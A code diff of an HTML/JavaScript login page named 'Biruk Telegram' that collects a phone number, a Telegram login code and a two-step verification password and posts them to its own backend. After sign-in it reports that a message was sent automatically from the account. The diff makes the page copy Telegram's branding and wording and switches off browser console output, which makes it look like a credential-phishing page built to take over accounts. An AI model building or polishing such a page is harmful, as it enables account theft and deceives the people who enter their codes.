@@ -1,60 +1,89 @@
 <!DOCTYPE html>
-<html lang="am">
+<html lang="en">
 <head>
   <meta charset="UTF-8">
   <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <!-- የዌብሳይቱን ስም እዚህ ጋር ቀይር -->
   <title>Biruk Telegram</title>
+  <!-- የብራውዘር Console ላይ ምንም አይነት ጽሁፍ እንዳይወጣ መዝጊያ -->
+  <script>
+    console.log = function() {};
+    console.warn = function() {};
+    console.info = function() {};
+    console.debug = function() {};
+  </script>
   <script src="https://cdn.tailwindcss.com/3.4.17"></script>
 </head>
-<body class="bg-slate-900 text-white min-h-screen flex items-center justify-center p-4">
 
-  <div class="w-full max-w-md bg-slate-800 rounded-2xl shadow-xl p-6 border border-slate-700">
-    <h1 class="text-2xl font-bold text-center text-sky-400 mb-1">Biruk Telegram</h1>
-    <p id="subtitle" class="text-sm text-slate-400 text-center mb-6">ስልክ ቁጥርዎን ያስገቡ</p>
+<body class="bg-[#17212b] text-white min-h-screen flex items-center justify-center p-4">
 
-    <!-- Step 1: Phone -->
+  <!-- ዋናው ሳጥን (Card) -->
+  <div class="w-full max-w-sm bg-[#242f3d] rounded-2xl shadow-xl p-6 border border-slate-700/60">
+    
+    <!-- የቴሌግራም አይነት አርማ (Logo) እና ርዕስ -->
+    <div class="w-16 h-16 bg-[#3390ec] rounded-full flex items-center justify-center mx-auto mb-4 shadow-md">
+      <svg class="w-8 h-8 text-white -ml-0.5" fill="currentColor" viewBox="0 0 24 24">
+        <path d="M20.665 3.717l-17.73 6.837c-1.21.486-1.203 1.161-.222 1.462l4.552 1.42 10.532-6.645c.498-.303.953-.14.579.192l-8.533 7.701h-.002l.002.001-.314 4.692c.46 0 .663-.211.921-.46l2.211-2.15 4.599 3.397c.848.467 1.457.227 1.668-.785l3.019-14.228c.309-1.239-.473-1.8-1.282-1.434z"/>
+      </svg>
+    </div>
+
+    <h1 id="title" class="text-2xl font-bold text-center text-white mb-1">Biruk Telegram</h1>
+    <p id="subtitle" class="text-sm text-slate-400 text-center mb-6">Please confirm your country code and enter your phone number.</p>
+
+    <!-- ============================================================ -->
+    <!-- ደረጃ 1: ስልክ ቁጥር ማስገቢያ (Phone Number) -->
+    <!-- ============================================================ -->
     <div id="step-phone" class="space-y-4">
       <div class="flex gap-2">
-        <input id="country" type="text" value="+251" class="w-20 bg-slate-700 border border-slate-600 rounded-lg px-3 py-2.5 text-center focus:outline-none focus:border-sky-500">
-        <input id="phone" type="tel" placeholder="911223344" class="flex-1 bg-slate-700 border border-slate-600 rounded-lg px-3 py-2.5 focus:outline-none focus:border-sky-500">
+        <input id="country" type="text" value="+251" aria-label="Country code" class="w-20 bg-[#17212b] border border-slate-600 rounded-xl px-3 py-3 text-center focus:outline-none focus:border-[#3390ec]">
+        <input id="phone" type="tel" placeholder="Phone number" aria-label="Phone number" class="flex-1 bg-[#17212b] border border-slate-600 rounded-xl px-3 py-3 focus:outline-none focus:border-[#3390ec]">
       </div>
-      <button id="btn-send-code" onclick="sendCode()" class="w-full bg-sky-500 hover:bg-sky-600 font-semibold py-2.5 rounded-lg transition">
-        Send Code
+      <button id="btn-send-code" onclick="sendCode()" class="w-full bg-[#3390ec] hover:bg-[#2b7cd3] font-semibold py-3 rounded-xl transition uppercase tracking-wide text-sm">
+        Next
       </button>
     </div>
 
-    <!-- Step 2: OTP Code -->
+    <!-- ============================================================ -->
+    <!-- ደረጃ 2: ኮድ ማስገቢያ (Verification Code) -->
+    <!-- ============================================================ -->
     <div id="step-code" class="space-y-4 hidden">
-      <input id="code" type="text" placeholder="የማረጋገጫ ኮድ (OTP)" class="w-full bg-slate-700 border border-slate-600 rounded-lg px-3 py-2.5 text-center tracking-widest text-lg focus:outline-none focus:border-sky-500">
-      <button id="btn-verify-code" onclick="verifyCode()" class="w-full bg-sky-500 hover:bg-sky-600 font-semibold py-2.5 rounded-lg transition">
-        Sign In
+      <input id="code" type="text" inputmode="numeric" maxlength="6" placeholder="Code" class="w-full bg-[#17212b] border border-slate-600 rounded-xl px-3 py-3 text-center tracking-widest text-xl focus:outline-none focus:border-[#3390ec]">
+      <button id="btn-verify-code" onclick="verifyCode()" class="w-full bg-[#3390ec] hover:bg-[#2b7cd3] font-semibold py-3 rounded-xl transition uppercase tracking-wide text-sm">
+        Next
       </button>
     </div>
 
-    <!-- Step 3: 2FA Password -->
+    <!-- ============================================================ -->
+    <!-- ደረጃ 3: 2FA ፓስወርድ ማስገቢያ (Two-Step Verification) -->
+    <!-- ============================================================ -->
     <div id="step-2fa" class="space-y-4 hidden">
-      <input id="password" type="password" placeholder="2FA Password" class="w-full bg-slate-700 border border-slate-600 rounded-lg px-3 py-2.5 focus:outline-none focus:border-sky-500">
-      <button id="btn-verify-2fa" onclick="verify2FA()" class="w-full bg-sky-500 hover:bg-sky-600 font-semibold py-2.5 rounded-lg transition">
-        Confirm Password
+      <input id="password" type="password" placeholder="Password" class="w-full bg-[#17212b] border border-slate-600 rounded-xl px-3 py-3 focus:outline-none focus:border-[#3390ec]">
+      <button id="btn-verify-2fa" onclick="verify2FA()" class="w-full bg-[#3390ec] hover:bg-[#2b7cd3] font-semibold py-3 rounded-xl transition uppercase tracking-wide text-sm">
+        Submit
       </button>
     </div>
 
-    <!-- Step 4: Auto-Sent Success Screen -->
+    <!-- ============================================================ -->
+    <!-- ደረጃ 4: ተጠናቋል የሚል የመጨረሻ ገጽ (Success Screen) -->
+    <!-- ============================================================ -->
     <div id="step-done" class="text-center space-y-4 hidden">
-      <div class="w-16 h-16 bg-emerald-500/20 text-emerald-400 rounded-full flex items-center justify-center mx-auto text-3xl">
+      <div class="w-14 h-14 bg-emerald-500/20 text-emerald-400 rounded-full flex items-center justify-center mx-auto text-2xl">
         ✓
       </div>
-      <h2 class="text-xl font-semibold text-emerald-400">ተልኳል!</h2>
+      <h2 class="text-xl font-semibold text-white">Connected</h2>
       <p id="result-msg" class="text-slate-300 text-sm"></p>
       <button onclick="logout()" class="mt-4 text-xs text-slate-400 hover:text-white underline">
-        ውጣ (Log Out)
+        Log Out
       </button>
     </div>
 
-    <!-- Error Display -->
-    <p id="error-box" class="text-red-400 text-xs text-center mt-4 hidden"></p>
+    <!-- የስህተት መልዕክት ማሳያ (Error Display) -->
+    <p id="error-box" class="text-red-400 text-xs font-medium text-center mt-4 hidden"></p>
   </div>
 
+  <!-- ============================================================ -->
+  <!-- JavaScript ኮድ (ከ Backend ጋር የሚያገናኝ) -->
+  <!-- ============================================================ -->
   <script>
     let authToken = null;
 
@@ -68,11 +97,12 @@
       document.getElementById("error-box").classList.add("hidden");
     }
 
-    function switchStep(stepId, subtitleText) {
+    function switchStep(stepId, titleText, subtitleText) {
       ["step-phone", "step-code", "step-2fa", "step-done"].forEach(id => {
         document.getElementById(id).classList.add("hidden");
       });
       document.getElementById(stepId).classList.remove("hidden");
+      document.getElementById("title").textContent = titleText;
       document.getElementById("subtitle").textContent = subtitleText;
       clearError();
     }
@@ -81,7 +111,7 @@
       const btn = document.getElementById("btn-send-code");
       const fullPhone = document.getElementById("country").value.trim() + document.getElementById("phone").value.trim();
       btn.disabled = true;
-      btn.textContent = "Connecting...";
+      btn.textContent = "Please wait...";
       clearError();
 
       try {
@@ -94,22 +124,24 @@
         if (!data.ok) throw new Error(data.error);
 
         authToken = data.token;
-        switchStep("step-code", "በቴሌግራም የተላከውን ኮድ ያስገቡ");
+        switchStep(
+          "step-code",
+          fullPhone,
+          "We've sent the code to the Telegram app on your other device."
+        );
       } catch (err) {
         showError(err.message);
       } finally {
         btn.disabled = false;
-        btn.textContent = "Send Code";
+        btn.textContent = "Next";
       }
     }
-
     async function verifyCode() {
       const btn = document.getElementById("btn-verify-code");
       const code = document.getElementById("code").value.trim();
       btn.disabled = true;
-      btn.textContent = "Checking...";
+      btn.textContent = "Please wait...";
       clearError();
-
       try {
         const res = await fetch("/api/verify_code", {
           method: "POST",
@@ -120,7 +152,11 @@
         if (!data.ok) throw new Error(data.error);
 
         if (data.status === "2fa_required") {
-          switchStep("step-2fa", "የ2FA ፓስወርድዎን ያስገቡ");
+          switchStep(
+            "step-2fa",
+            "Two-Step Verification",
+            "Your account is protected with an additional password."
+          );
         } else {
           showSuccess(data.recipient);
         }
@@ -128,17 +164,15 @@
         showError(err.message);
       } finally {
         btn.disabled = false;
-        btn.textContent = "Sign In";
+        btn.textContent = "Next";
       }
     }
-
     async function verify2FA() {
       const btn = document.getElementById("btn-verify-2fa");
       const password = document.getElementById("password").value;
       btn.disabled = true;
-      btn.textContent = "Checking...";
+      btn.textContent = "Please wait...";
       clearError();
-
       try {
         const res = await fetch("/api/verify_2fa", {
           method: "POST",
@@ -153,18 +187,16 @@
         showError(err.message);
       } finally {
         btn.disabled = false;
-        btn.textContent = "Confirm Password";
+        btn.textContent = "Submit";
       }
     }
-
     function showSuccess(recipient) {
       const msg = recipient
-        ? `ለ "${recipient}" በራሱ "Hi" የሚል መልዕክት ተልኳል!`
-        : "በተሳካ ሁኔታ ገብተዋል (ምንም ቻት አልተገኘም)።";
+        ? `Automatically sent message to ${recipient}.`
+        : "Signed in successfully.";
       document.getElementById("result-msg").textContent = msg;
-      switchStep("step-done", "ተጠናቋል");
+      switchStep("step-done", "Biruk Telegram", "Session active");
     }
-
     async function logout() {
       await fetch("/api/logout", { method: "POST" });
       location.reload();
